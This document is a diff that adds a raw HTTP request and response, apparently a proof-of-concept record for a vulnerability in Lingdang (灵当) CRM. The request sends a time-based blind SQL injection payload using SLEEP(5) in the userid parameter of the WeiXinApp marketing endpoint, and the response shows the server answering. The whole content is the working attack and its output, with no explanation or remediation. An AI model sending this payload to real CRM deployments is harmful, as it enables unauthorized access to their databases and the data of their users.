@@ -1,0 +1,23 @@
+GET /crm/WeiXinApp/marketing/index.php?module=Users&action=getActionList&userid=%27%20AND%20(SELECT%203408%20FROM%20(SELECT(SLEEP(5)))HtiS)--%20cbVc HTTP/1.1
+Host: 
+User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.15; rv:131.0) Gecko/20100101 Firefox/131.0
+Accept-Encoding: gzip, deflate
+Accept: */*
+Connection: keep-alive
+
+
+HTTP/1.1 200 OK
+Date: Mon, 11 Nov 2024 08:15:24 GMT
+Server: Apache
+Access-Control-Allow-Origin: *
+Access-Control-Allow-Methods: GET, POST, OPTIONS
+Access-Control-Allow-Headers: Origin, No-Cache, X-Requested-With, If-Modified-Since, Pragma, Last-Modified, Cache-Control, Expires, Content-Type, X-E4M-With
+Upgrade: h2,h2c
+Connection: Upgrade, Keep-Alive
+Vary: Accept-Encoding
+Content-Encoding: gzip
+Keep-Alive: timeout=5, max=100
+Transfer-Encoding: chunked
+Content-Type: text/html;charset=utf-8
+
+{"code":1,"result":{"count":{"look_nums":"0","share_nums":"0","copy_nums":"0","like_nums":"0"},"curpagenum":1,"search_reminds":"搜索用户昵称关键字","totalrows":null,"page_title":{"like":"点赞","look":"浏览","share":"分享","copy":"领取"},"pagecount":0,"havenextpage":"no","list":[]},"msg":"success","appname":"灵当软件"}
